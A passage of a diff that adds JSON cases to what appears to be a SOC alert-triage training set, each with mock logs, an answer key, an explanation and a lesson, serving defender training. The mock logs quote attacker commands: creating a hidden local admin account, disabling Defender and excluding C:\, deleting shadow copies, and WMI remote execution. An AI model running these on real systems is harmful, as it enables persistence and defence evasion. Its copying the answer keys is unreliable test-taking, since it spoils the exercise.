+        "MediaPlay.exe loaded C:\\Users\\Public\\Music\\mp\\mpcore.dll"
+       ],
+       [
+        "13:11",
+        "Network",
+        "MediaPlay.exe -> 203.0.113.44:443"
+       ]
+      ]
+     }
+    },
+    "proc": "explorer.exe\n └─ cmd.exe (from Payslip.lnk)\n     └─ C:\\Users\\Public\\Music\\mp\\MediaPlay.exe",
+    "context": "MediaPlay is not installed on WS-0790 and is not in the software catalogue.",
+    "email": "13:05 'Your December payslip' with attachment Payslip_Dec.iso from an external sender."
+   },
+   "key": [
+    "hash",
+    "edr"
+   ],
+   "why": "An ISO attachment dropped a genuine signed player next to a small unsigned DLL with the name it expects. When the player started, it loaded the attacker's DLL from its own folder, so the malicious code runs inside a trusted, signed process.",
+   "lesson": "A signed EXE outside its normal install path, next to an unsigned DLL it expects to load = DLL side-loading. The signature makes the process look trustworthy; judge the DLL instead.",
+   "topics": [
+    "T1574.002 DLL Side-Loading",
+    "Defense evasion"
+   ],
+   "near": {
+    "lolbin_proxy": "This isn't a Windows binary running a script. A signed third-party EXE is loading a fake DLL that sits next to it."
+   }
+  },
+  {
+   "id": "soc-0062",
+   "dx": "backup_job",
+   "from": "UEBA alert",
+   "subj": "18 GB uploaded to cloud from a brand-new laptop in one evening",
+   "body": "User upload volume 30x baseline. User p.olsen, device LT-6012 (enrolled yesterday). Destination: the company's file-sync tenant, corp-my.files.example.",
+   "c": {
+    "proxy": {
+     "table": {
+      "columns": [
+       "Time",
+       "Device",
+       "Process",
+       "SNI",
+       "Bytes out"
+      ],
+      "rows": [
+       [
+        "18:02",
+        "LT-6012",
+        "OneDrive.exe",
+        "corp-my.files.example",
+        "2.4 GB"
+       ],
+       [
+        "19:00",
+        "LT-6012",
+        "OneDrive.exe",
+        "corp-my.files.example",
+        "8.1 GB"
+       ],
+       [
+        "20:00",
+        "LT-6012",
+        "OneDrive.exe",
+        "corp-my.files.example",
+        "7.6 GB"
+       ]
+      ]
+     }
+    },
+    "cloudaudit": "FileUploaded x21,400 into p.olsen's own corporate OneDrive (Desktop, Documents, Pictures). File names match the content of his old laptop LT-4021.",
+    "edr": "Yesterday 15:20: USB mass storage connected to LT-6012 by service desk account tech-adm03 during setup; profile copied from it.",
+    "change": "REQ-7731: laptop replacement LT-4021 -> LT-6012 for p.olsen, completed 2026-12-06. Known Folder Move is enabled by policy.",
+    "ask": "\"Yes, new laptop. The service desk copied my stuff across and it's been syncing ever since.\""
+   },
+   "key": [
+    "cloudaudit",
+    "change"
+   ],
+   "why": "After a laptop swap, the technician copied the old profile across and folder backup uploaded it all to the user's own corporate OneDrive. The destination is the company's tenant, and the USB use was the technician during setup.",
+   "lesson": "Initial sync after a device swap or a folder-redirection rollout is a classic volume spike. Check whether the destination tenant is yours or personal, and check the device lifecycle record, before calling it exfiltration.",
+   "topics": [
+    "Data loss prevention",
+    "Tuning"
+   ],
+   "near": {
+    "insider_usb": "The USB was the service desk copying the profile during setup.",
+    "exfil_cloud_storage": "Which tenant? It's the user's own corporate OneDrive."
+   }
+  },
+  {
+   "id": "soc-0063",
+   "dx": "wmi_lateral",
+   "from": "EDR alert",
+   "subj": "Management instrumentation process launched rundll32 on SQL02",
+   "body": "Alert: rundll32.exe with a DLL in C:\\Windows\\Temp, started by the Windows management provider host. No user logged on at the console.",
+   "c": {
+    "proc": "svchost.exe (DcomLaunch)\n └─ WmiPrvSE.exe -secured -Embedding\n     └─ cmd.exe /Q /c rundll32.exe C:\\Windows\\Temp\\sql.dll,Run 1> \\\\127.0.0.1\\ADMIN$\\__1765160411.33 2>&1",
+    "ad": "4624 Logon Type 3, NTLM, CORP\\adm-dba2 from 10.30.9.40 (WS-1940) at 02:11.",
+    "proxy": "Firewall: WS-1940 -> SQL02 TCP 135, then TCP 49712 (dynamic RPC) at 02:11. No service creation, no SMB file copy beforehand apart from sql.dll at 02:10.",
+    "context": "adm-dba2: DBA admin account. DBAs work only from the jump host ADMIN-JMP01; WS-1940 is a Sales PC.",
+    "change": "No DBA work scheduled."
+   },
+   "key": [
+    "proc",
+    "proxy"
+   ],
+   "why": "Commands arrive over DCOM/RPC (port 135 plus a dynamic port) and run under WmiPrvSE.exe, with output redirected to a temp file on ADMIN$. That is the pattern of remote WMI execution tools, using a DBA account from a Sales PC.",
+   "lesson": "WmiPrvSE.exe spawning cmd with output redirected to \\\\127.0.0.1\\ADMIN$\\__<timestamp> is the signature of remote WMI execution. Check the RPC connections and the account's normal source; admin accounts should only come from jump hosts.",
+   "topics": [
+    "T1047 Windows Management Instrumentation",
+    "Lateral movement"
+   ],
+   "near": {
+    "psexec_lateral": "No service was created. The command came in over DCOM/RPC (135 plus a dynamic port), not as a service."
+   }
+  },
+  {
+   "id": "soc-0064",
+   "dx": "helpdesk_social_eng",
+   "from": "SIEM alert",
+   "subj": "Field technician's password reset by phone, then a sign-in from abroad",
+   "body": "Ticket INC-4530: someone phoning as k.osei (field technician) said he was locked out on a customer site; the agent reset his password and MFA at 16:05. At 16:09, sign-in from 198.51.100.240. The real k.osei is on a train with no signal.",
+   "c": {
+    "cloudaudit": {
+     "table": {
+      "columns": [
+       "Time",
+       "Activity",
+       "Actor",
+       "Detail"
+      ],
+      "rows": [
+       [
+        "16:05",
+        "Reset user password",
+        "svcdesk-agent07",
+        "k.osei"
+       ],
+       [
+        "16:06",
+        "Delete authentication method",
+        "svcdesk-agent07",
+        "k.osei's phone (Authenticator)"
+       ],
+       [
+        "16:09",
+        "User registered security info",
+        "k.osei",
+        "new Authenticator, from 198.51.100.240"
+       ],
+       [
+        "16:12",
+        "MailItemsAccessed",
+        "k.osei",
+        "from 198.51.100.240"
+       ]
+      ]
+     }
+    },
+    "ask": "Agent: \"He knew his employee ID and his manager's name and sounded stressed, so I reset both. I didn't call him back.\"",
+    "context": "Employee IDs and managers are visible on the intranet org chart and on public social media profiles.",
+    "change": "No change or approved test. Procedure requires a call-back to the number in the HR system for any MFA reset.",
+    "ti": "198.51.100.240: VPS provider, not an assessment firm."
+   },
+   "key": [
+    "cloudaudit",
+    "ask"
+   ],
+   "why": "A caller passed the service desk's identity check using publicly available facts and got both the password and MFA reset, then registered his own Authenticator minutes later. The attacker never needed to phish the user.",
+   "lesson": "Identity checks based on facts anyone can look up (employee ID, manager) don't verify identity. For password and MFA resets, call back on a number from HR records, or verify in person or on video.",
+   "topics": [
+    "T1656 Impersonation",
+    "Identity"
+   ],
+   "near": {
+    "mfa_method_added": "The new Authenticator is the result. How did the attacker get the chance to register it?",
+    "authorized_pentest": "No engagement covers this, and the source is a VPS, not a tester's listed IP."
+   }
+  },
+  {
+   "id": "soc-0065",
+   "dx": "rdp_lateral",
+   "from": "Identity threat detection",
+   "subj": "Interactive logon on FIN-APP01 coming from the reception PC",
+   "body": "Alert: first-time logon path. CORP\\f.dahl logged on to FIN-APP01 (10.10.9.21) from RECEP-01 (10.30.1.5) at 19:42, interactive session.",
+   "c": {
+    "ad": {
+     "table": {
+      "columns": [
+       "Time",
+       "Host",
+       "Event",
+       "Account",
+       "Logon Type",
+       "Source"
+      ],
+      "rows": [
+       [
+        "19:35",
+        "RECEP-01",
+        "4624",
+        "c.ali",
+        "10",
+        "10.99.0.23 (VPN pool)"
+       ],
+       [
+        "19:42",
+        "FIN-APP01",
+        "4624",
+        "f.dahl",
+        "10",
+        "10.30.1.5 (RECEP-01)"
+       ],
+       [
+        "19:58",
+        "FIN-APP01",
+        "4634",
+        "f.dahl",
+        "10",
+        "-"
+       ]
+      ]
+     }
+    },
+    "signin": "VPN: c.ali connected at 19:33 from 203.0.113.95 with password only (VPN has no MFA). c.ali, the receptionist, says she was at home and offline.",
+    "proxy": "Firewall: TCP 3389 RECEP-01 -> FIN-APP01, 19:42-19:58, allowed by flat internal rules.",
+    "edr": "FIN-APP01, f.dahl session: opened the payment export folder and the banking client; clipboard redirection used. RECEP-01: a file 'passwords.xlsx' on the desktop contains f.dahl's password.",
+    "context": "f.dahl: finance manager, left the office at 17:00."
+   },
+   "key": [
+    "ad",
+    "signin"
+   ],
+   "why": "An attacker came in through the VPN with the receptionist's password, RDP'd to her PC, found the finance manager's password in a spreadsheet there and RDP'd onward to the finance server. Full interactive sessions with real passwords.",
+   "lesson": "Logon Type 10 between two hosts that never talk is lateral RDP. Map the chain backwards (VPN -> first host -> next host), require MFA on VPN, and allow RDP to servers only from admin jump hosts.",
+   "topics": [
+    "T1021.001 Remote Desktop Protocol",
+    "Lateral movement"
+   ],
+   "near": {
+    "pass_the_hash": "These are full interactive (type 10) logons with real passwords, not NTLM network logons with a hash."
+   }
+  },
+  {
+   "id": "soc-0066",
+   "dx": "token_theft_replay",
+   "from": "Identity protection alert",
+   "subj": "Same sign-in token used from Zurich and a hosting IP within 3 minutes",
+   "body": "A sign-in started from d.keller's home PC in Zurich at 08:02 was reused from 203.0.113.177 (VPS) at 08:05. MFA shown as already done.",
+   "c": {
+    "signin": {
+     "table": {
+      "columns": [
+       "Time (UTC)",
+       "IP",
+       "Location",
+       "Device",
+       "Type",
+       "MFA detail",
+       "Session ID"
+      ],
+      "rows": [
+       [
+        "08:02",
+        "192.0.2.77",
+        "Zurich, CH",
+        "Windows 10 / Chrome, unmanaged",
+        "Interactive",
+        "Authenticator push",
+        "7f3a...c91"
+       ],
+       [
+        "08:05",
+        "203.0.113.177",
+        "Frankfurt, DE",
+        "(none)",
+        "Non-interactive",
+        "MFA requirement satisfied by claim in the token",
+        "7f3a...c91"
+       ],
+       [
+        "08:19",
+        "203.0.113.177",
+        "Frankfurt, DE",
+        "(none)",
+        "Non-interactive",
+        "MFA requirement satisfied by claim in the token",
+        "7f3a...c91"
+       ]
+      ]
+     }
+    },
+    "cloudaudit": "08:06-08:20 from 203.0.113.177: MailItemsAccessed x900; searches for 'password' and 'invoice'.",
+    "email": "No phishing emails or link clicks for d.keller in the last 7 days.",
+    "ask": "\"I checked webmail from the family PC at home this morning. My son downloads a lot of games on it.\"",
+    "edr": "d.keller's managed laptop: clean, and not used this morning."
+   },
+   "key": [
+    "signin",
+    "ask"
+   ],
+   "why": "The session that d.keller legitimately started on his unmanaged home PC was replayed 3 minutes later from a VPS, with MFA counted as already done. With no phishing involved, the cookie was most likely stolen by malware on the family PC.",
+   "lesson": "The same session reused from another IP minutes later, with MFA 'satisfied by claim in the token', means the session was stolen, not the password. Revoke sessions, and require compliant devices so tokens from unmanaged PCs aren't worth stealing.",
+   "topics": [
+    "T1550.004 Web Session Cookie",
+    "Entra ID"
+   ],
+   "near": {
+    "aitm_phish": "No phishing email or proxy page here: he signed in normally on the real site, from his own home PC.",
+    "browser_cred_theft": "That's probably how it was stolen, on a PC you can't see. What do your logs prove happened to the session?"
+   }
+  },
+  {
+   "id": "soc-0067",
+   "dx": "svc_account_misconfig",
+   "from": "SIEM alert",
+   "subj": "Kerberos pre-auth failures for svc-monitor from 12 servers",
+   "body": "4771 with failure code 0x18 for svc-monitor from 12 different server IPs, 1,300 events since 09:00. Alert logic: possible password spray (many sources).",
+   "c": {
+    "ad": {
+     "table": {
+      "columns": [
+       "Time",
+       "Event",
+       "Account",
+       "Client Address",
+       "Failure Code"
+      ],
+      "rows": [
+       [
+        "09:00:14",
+        "4771",
+        "svc-monitor",
+        "::ffff:10.10.5.41",
+        "0x18"
+       ],
+       [
+        "09:00:15",
+        "4771",
+        "svc-monitor",
+        "::ffff:10.10.5.42",
+        "0x18"
+       ],
+       [
+        "09:00:17",
+        "4771",
+        "svc-monitor",
+        "::ffff:10.10.5.47",
+        "0x18"
+       ],
+       [
+        "09:02:14",
+        "4771",
+        "svc-monitor",
+        "::ffff:10.10.5.41",
+        "0x18"
+       ]
+      ]
+     },
+     "note": "One account only. The 12 sources are the app servers that run the monitoring agent. 0x18 = wrong password."
+    },
+    "change": "CHG-8877: svc-monitor password changed at 08:55 after it was found in a script on a file share. Updating the agents on the 12 servers is a separate task, not done yet.",
+    "edr": "MonAgent service on each server logs 'Kerberos authentication failed' since 09:00 and retries every 2 minutes.",
+    "context": "svc-monitor: service account for the MonAgent service on 12 app servers.",
+    "ti": "No external IPs involved."
+   },
+   "key": [
+    "ad",
+    "change"
+   ],
+   "why": "The password was changed at 08:55 and the 12 servers that use the account still have the old one, so their agents fail Kerberos pre-authentication every 2 minutes. Many sources, but one account, all internal, starting right after the change.",
+   "lesson": "4771 with 0x18 = wrong password at Kerberos pre-auth. One account failing from many internal servers right after a reset means the servers hold the old password. Update all consumers in the same change, or use a gMSA.",
+   "topics": [
+    "Service accounts",
+    "Kerberos"
+   ],
+   "near": {
+    "password_spray": "A spray hits many accounts from a few sources. This is one account failing from your own 12 servers."
+   }
+  },
+  {
+   "id": "soc-0068",
+   "dx": "rogue_local_admin",
+   "from": "Weekly privileged-access report",
+   "subj": "Account 'support$' appeared in Administrators on 6 servers",
+   "body": "6 servers have a member 'support$' in the built-in Administrators group that wasn't there last week. Nobody on the Server team recognises it.",
+   "c": {
+    "ad": {
+     "table": {
+      "columns": [
+       "Time",
+       "Host",
+       "Event",
+       "Detail"
+      ],
+      "rows": [
+       [
+        "Sat 03:12",
+        "SRV-APP03",
+        "4720 A user account was created",
+        "support$ (local SAM), by SYSTEM"
+       ],
+       [
+        "Sat 03:12",
+        "SRV-APP03",
+        "4732 Member added to security-enabled local group",
+        "support$ -> Administrators"
+       ],
+       [
+        "Sat 03:13-03:20",
+        "5 more servers",
+        "4720 + 4732",
+        "same pattern"
+       ],
+       [
+        "Sun 21:10",
+        "SRV-APP03",
+        "4624 Logon Type 3",
+        "support$ from 10.99.0.44 (VPN pool)"
+       ]
+      ]
+     }
+    },
+    "proc": "services.exe\n └─ cmd.exe /c net user support$ ******** /add && net localgroup administrators support$ /add\n     (service 'updsvc' created at 03:12 and deleted at 03:12)",
+    "change": "No change. Server team accounts use the 'adm-' prefix; no team uses names ending in $, which keeps them out of the 'net user' listing.",
+    "context": "support$ is not in any joiner or access-request record."
+   },
+   "key": [
+    "ad",
+    "change"
+   ],
+   "why": "A short-lived remote service created a hidden-looking local account on each server and made it an administrator. It was used over the VPN the next evening. It is a backdoor account for coming back later.",
+   "lesson": "New local admin accounts with names ending in $ or imitating 'support' or 'backup' are backdoors. Compare local Administrators against a baseline regularly, remove them, and find how they were created.",
+   "topics": [
+    "T1136.001 Local Account",
+    "Persistence"
+   ],
+   "near": {
+    "priv_group_add": "That's about adding an existing domain account to a domain group. Here a brand-new local account was created on each server.",
+    "psexec_lateral": "That's how the command got there. What did it leave behind?"
+   }
+  },
+  {
+   "id": "soc-0069",
+   "dx": "admin_script",
+   "from": "EDR alert",
+   "subj": "Defender exclusion added for SQL data folders on 22 servers",
+   "body": "Alert: antivirus exclusion created (ExclusionPath). 22 hosts at 11:00. Initiator: SYSTEM.",
+   "c": {
+    "proc": "CcmExec.exe (ConfigMgr agent)\n └─ Endpoint Protection policy 'SQL Servers - AV exclusions' applied\n     (HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Exclusions\\Paths)",
+    "change": "CHG-8884: apply database-vendor recommended AV exclusions for SQL data and log files on SQL servers, after I/O latency incident INC-4511. Approved by Security Architecture.",
+    "edr": "Real-time protection still on, tamper protection on. Exclusions are only D:\\Data\\*.mdf, *.ndf and L:\\Logs\\*.ldf. No process exclusions, no tamper events.",
+    "context": "All 22 hosts are in the 'SQL Servers' collection."
+   },
+   "key": [
+    "change",
+    "edr"
+   ],
+   "why": "The exclusion came from a central management policy, is limited to database file types, and matches an approved change after a performance incident. Protection is otherwise fully on.",
+   "lesson": "AV exclusions are a favourite attacker trick, so always alert on them. Judge them by source (central policy vs a local command), scope (specific file types vs C:\\ or a whole process) and approval.",
+   "topics": [
+    "Endpoint protection",
+    "Configuration management"
+   ],
+   "near": {
+    "defense_tamper": "Tampering switches protection off or excludes attacker paths without approval. These are narrow, approved, policy-pushed exclusions."
+   }
+  },
+  {
+   "id": "soc-0070",
+   "dx": "legacy_auth_abuse",
+   "from": "SIEM alert",
+   "subj": "Mail protocol logins succeed with only a password for m.fischer",
+   "body": "MFA is enforced for m.fischer, yet the sign-in log shows 40 successful single-factor sign-ins from 198.51.100.36 in 2 hours, client app shown as an older mail protocol.",
+   "c": {
+    "signin": {
+     "table": {
+      "columns": [
+       "Time (UTC)",
+       "IP",
+       "Client app",
+       "Authentication",
+       "Conditional Access",
+       "Result"
+      ],
+      "rows": [
+       [
+        "02:10",
+        "198.51.100.36",
+        "IMAP4",
+        "Single-factor",
+        "Not applied",
+        "Success"
+       ],
+       [
+        "02:14",
+        "198.51.100.36",
+        "IMAP4",
+        "Single-factor",
+        "Not applied",
+        "Success"
+       ],
+       [
+        "03:55",
+        "198.51.100.36",
+        "IMAP4",
+        "Single-factor",
+        "Not applied",
+        "Success"
+       ]
+      ]
+     },
+     "note": "The 'Require MFA' policy targets 'Browser' and 'Mobile apps and desktop clients' only; 'Other clients' (legacy authentication) is not included."
+    },
+    "cloudaudit": "Exchange: IMAP enabled for all mailboxes (organisation default). MailItemsAccessed via IMAP4: 2,400 items.",
+    "related": "m.fischer was in last week's password spray with result 50074 (correct password, MFA required).",
+    "ti": "198.51.100.36: reported for mail-protocol credential abuse.",
+    "ask": "\"I only use Outlook and the phone app.\""
+   },
+   "key": [
+    "signin",
+    "cloudaudit"
+   ],
+   "why": "The attacker got m.fischer's password from the spray, saw MFA block modern sign-ins, and switched to IMAP. Legacy protocols can't do MFA and the policy doesn't cover them, so the password alone opened the mailbox.",
+   "lesson": "IMAP, POP and SMTP AUTH can't do MFA, so a policy that skips 'other clients' leaves a password-only door. Block legacy authentication tenant-wide and disable the protocols on mailboxes.",
+   "topics": [
+    "T1078 Valid Accounts",
+    "Exchange Online"
+   ],
+   "near": {
+    "mfa_fatigue": "No MFA prompt was ever sent: the protocol can't do MFA.",
+    "impossible_travel_real": "The account was taken over, yes. How did a password alone get past an MFA policy?"
+   }
+  },
+  {
+   "id": "soc-0071",
+   "dx": "dev_tooling",
+   "from": "Cloud security alert",
+   "subj": "Cloud role assumed from an IP range never seen before",
+   "body": "AssumeRoleWithWebIdentity for role ci-deploy from 198.51.100.0/27 addresses, 40 times since 10:00. All previous calls came from 192.0.2.130 (old CI NAT).",
+   "c": {
+    "cloudaudit": {
+     "table": {
+      "columns": [
+       "Time (UTC)",
+       "eventName",
+       "sourceIPAddress",
+       "Identity / subject"
+      ],
+      "rows": [
+       [
+        "10:02:11",
+        "AssumeRoleWithWebIdentity",
+        "198.51.100.7",
+        "token.ci.example: repo:example-org/orders:ref:refs/heads/main"
+       ],
+       [
+        "10:02:40",
+        "PutObject",
+        "198.51.100.7",
+        "assumed-role/ci-deploy (artifacts bucket)"
+       ],
+       [
+        "10:03:05",
+        "UpdateService",
+        "198.51.100.7",
+        "assumed-role/ci-deploy (orders-prod)"
+       ],
+       [
+        "10:31:18",
+        "AssumeRoleWithWebIdentity",
+        "198.51.100.12",
+        "token.ci.example: repo:example-org/billing:ref:refs/heads/main"
+       ]
+      ]
+     },
+     "note": "The role's trust policy only accepts tokens whose subject is an example-org repo on the main branch."
+    },
+    "change": "CHG-8880: move CI to hosted runners, new egress range 198.51.100.0/27, 2026-12-07.",
+    "context": "Role ci-deploy uses OIDC federation from the CI system. No static access keys exist for it.",
+    "ask": "Platform team: \"Yes, we switched to the hosted runners this morning. Sorry, we forgot to tell you.\""
+   },
+   "key": [
+    "cloudaudit",
+    "change"
+   ],
+   "why": "The new IPs are the CI system's new hosted runners. Each call uses a short-lived OIDC token whose subject is one of the company's own repos on main, which the trust policy enforces, and the actions are normal deployments.",
+   "lesson": "Federated credentials carry who requested them: check the token subject (repo, branch) and the trust policy before worrying about a new IP. After infrastructure moves, update the expected-IP baseline.",
+   "topics": [
+    "CI/CD",
+    "AWS"
+   ],
+   "near": {
+    "exposed_access_key": "No static key is involved: each call uses a short-lived token issued to your own repo's pipeline."
+   }
+  },
+  {
+   "id": "soc-0072",
+   "dx": "defense_tamper",
+   "from": "EDR health monitor",
+   "subj": "Security agent on WS-2034 stopped reporting at 22:41",
+   "body": "No telemetry from WS-2034 since 22:41. The last events received were local policy changes. The PC is still online and answering ping.",
+   "c": {
+    "edr": {
+     "table": {
+      "columns": [
+       "Time",
+       "Event",
+       "Detail"
+      ],
+      "rows": [
+       [
+        "22:37",
+        "Logon",
+        "4624 Logon Type 3, local account adm-local, from 10.30.6.11"
+       ],
+       [
+        "22:39",
+        "Process",
+        "powershell Set-MpPreference -DisableRealtimeMonitoring $true"
+       ],
+       [
+        "22:40",
+        "Process",
+        "powershell Add-MpPreference -ExclusionPath C:\\"
+       ],
+       [
+        "22:41",
+        "Driver load",
+        "C:\\Windows\\Temp\\drvx64.sys (old, vulnerable signed driver)"
+       ],
+       [
+        "22:41",
+        "Process end",
+        "EDR sensor process terminated"
+       ]
+      ]
+     }
+    },
+    "proc": "services.exe\n └─ cmd.exe (remote session as adm-local from 10.30.6.11)\n     └─ powershell.exe ...",
+    "context": "Tamper protection was disabled for this device group in 2025 for troubleshooting and never re-enabled. The local adm-local password is the same on every workstation (no LAPS).",
+    "change": "No maintenance on WS-2034."
+   },
+   "key": [
+    "edr",
+    "proc"
+   ],
+   "why": "Someone using the shared local admin password turned off real-time protection, excluded the whole C: drive, then loaded a vulnerable signed driver to kill the EDR sensor. The silence is the attacker blinding the host.",
+   "lesson": "A sensor that stops reporting while the host is still up is an alert, not an outage. Look for Set-MpPreference changes, broad exclusions and newly loaded drivers just before the silence. Keep tamper protection on and use LAPS.",
+   "topics": [
+    "T1562.001 Disable or Modify Tools",
+    "Endpoint protection"
+   ],
+   "near": {
+    "security_tool_activity": "The security tool isn't doing anything here: it was switched off.",
+    "ransomware_precursor": "Disabling defences often comes first, but this alert is about the tampering itself."
+   }
+  },
+  {
+   "id": "soc-0073",
+   "dx": "scheduled_task_benign",
+   "from": "EDR alert",
+   "subj": "vssadmin delete shadows on FILES04 at 03:00",
+   "body": "EDR: vssadmin.exe deleted a shadow copy on FILES04 at 03:00:12. Alert: possible ransomware recovery inhibition. The same thing happened every night this week.",
+   "c": {
+    "proc": "svchost.exe (Task Scheduler)\n └─ cmd.exe /c C:\\Scripts\\vss-rotate.cmd\n     └─ vssadmin delete shadows /for=D: /oldest /quiet",
+    "change": "STD-0050: VSS snapshot rotation on file servers. Snapshots at 07:00 and 12:00; the oldest is deleted at 03:00 to stay under the 10% storage limit. Owner: Storage team. Deployed 2026-12-01.",
+    "edr": "D: still has 63 shadow copies; exactly one removed per night. No bcdedit or wbadmin, no backup services stopped, no file renames.",
+    "ad": "Task runs as CORP\\svc-storage (Logon Type 4). vss-rotate.cmd unchanged since deployment; hash matches the change record."
+   },
+   "key": [
+    "proc",
+    "change"
+   ],
+   "why": "A scheduled storage housekeeping task removes the single oldest snapshot on one volume each night, as documented. Nothing else that ransomware does before encrypting is present.",
+   "lesson": "Read the arguments: 'delete shadows /all /quiet' is hostile, '/for=D: /oldest' on a schedule is housekeeping. Exclude that exact command line from that task, not vssadmin as a whole.",
+   "topics": [
+    "T1490 Inhibit System Recovery",
+    "Tuning"
+   ],
+   "near": {
+    "ransomware_precursor": "Ransomware wipes all shadow copies and disables recovery. This removes only the oldest one, on schedule."
+   }
+  },
+  {
+   "id": "soc-0074",
+   "dx": "dga_traffic",
+   "from": "Resolver analytics",
+   "subj": "Hundreds of failed name lookups from LT-7130 every hour",
+   "body": "The resolver gave LT-7130 1,900 'no such domain' answers in 4 hours, about 8 per minute, always for different names.",
+   "c": {
+    "dns": {
+     "table": {
+      "columns": [
+       "Time",
+       "Client",
+       "Query",
+       "Type",
+       "Response"
+      ],
+      "rows": [
+       [
+        "10:41:02",
+        "10.30.13.30",
+        "qkxmvbteoprw.example",
+        "A",
+        "NXDOMAIN"
+       ],
+       [
+        "10:41:09",
+        "10.30.13.30",
+        "zrthlpwqmcj.example.net",
+        "A",
+        "NXDOMAIN"
+       ],
+       [
+        "10:41:17",
+        "10.30.13.30",
+        "bwlxqozrnead.example.org",
+        "A",
+        "NXDOMAIN"
+       ],
+       [
+        "10:42:03",
+        "10.30.13.30",
+        "vmrclqopxze.example.org",
+        "A",
+        "NOERROR 203.0.113.61"
+       ]
+      ]
+     },
+     "note": "12-15 random letters, rotating across 3 TLDs, never repeated. One name resolved at 10:42."
+    },
+    "proxy": "10:42 LT-7130 -> 203.0.113.61:443, POST 1.1 KB, repeated every 10 minutes since.",
+    "edr": "All 1,900 queries come from C:\\Users\\a.lund\\AppData\\Roaming\\SysCache\\sc.exe (unsigned). Browsers produced no NXDOMAIN answers.",
+    "ti": "vmrclqopxze.example.org registered yesterday. 203.0.113.61: no reputation yet."
+   },
+   "key": [
+    "dns",
+    "edr"
+   ],
+   "why": "Malware on the laptop generates random domain names and tries them until one the operator has registered answers. One did at 10:42, and the malware immediately started talking to it.",
+   "lesson": "Bursts of NXDOMAIN for random, never-repeated names from one non-browser process, then a connection to the one name that resolved = DGA malware. Block and sinkhole that domain, and isolate the host.",
+   "topics": [
+    "T1568.002 Domain Generation Algorithms",
+    "DNS"
+   ],
+   "near": {
+    "dns_tunneling": "Tunneling uses one zone with data in long labels and gets answers. Here it's many different domains, nearly all nonexistent.",
+    "c2_beaconing": "The 10-minute POSTs are the result. How did the malware find its server?"
+   }
+  },
+  {
+   "id": "soc-0075",
+   "dx": "tor_proxy",
+   "from": "NDR alert",
+   "subj": "WS-2777 talking to dozens of hosting IPs on odd high ports",
+   "body": "NDR: WS-2777 opened TLS connections to 46 external IPs on 443 and a few unusual high ports. No SNI on most of them. User j.wu, Engineering.",
+   "c": {
+    "proxy": {
+     "table": {
+      "columns": [
+       "Time",
+       "Dest IP",
+       "Port",
+       "SNI",
+       "Bytes"
+      ],
+      "rows": [
+       [
+        "12:01:10",
+        "198.51.100.17",
+        "9001",
+        "(none)",
+        "48 KB"
+       ],
+       [
+        "12:01:11",
+        "203.0.113.201",
+        "443",
+        "www.k7d3fx2q.example",
+        "61 KB"
+       ],
+       [
+        "12:04:30",
+        "192.0.2.199",
+        "9001",
+        "(none)",
+        "1.2 MB"
+       ]
+      ]
+     },
+     "note": "Traffic bypasses the corporate web proxy (direct TLS)."
+    },
+    "ti": "41 of the 46 IPs are on the public Tor relay list (guard relays).",
+    "proc": "firefox.exe (portable, C:\\Users\\j.wu\\Desktop\\Tor Browser\\Browser\\)\n └─ tor.exe",
+    "hash": "tor.exe matches the official Tor Browser release. Not in the software catalogue.",
+    "ask": "\"I use Tor Browser to check our website from outside... and some other stuff. Is that not allowed?\"",
+    "context": "Acceptable use policy forbids anonymizing proxies on company devices: they bypass the web proxy and DLP."
+   },
+   "key": [
+    "ti",
+    "proc"
+   ],
+   "why": "The user runs a portable Tor Browser, so the PC connects to Tor guard relays (often on port 9001) and everything it browses leaves encrypted and invisible to the proxy and DLP.",
+   "lesson": "Many no-SNI TLS connections to hosting IPs, port 9001 and matches on the public relay list = Tor. Block known relays, and treat Tor on a corporate device as both a policy breach and a blind spot that malware also uses.",
+   "topics": [
+    "T1090.003 Multi-hop Proxy",
+    "Acceptable use"
+   ],
+   "accept": [
+    "unapproved_software"
+   ],
+   "near": {
+    "c2_beaconing": "No implant here: the user started this browser himself. What is the traffic going through?"
    }
   }
  ]
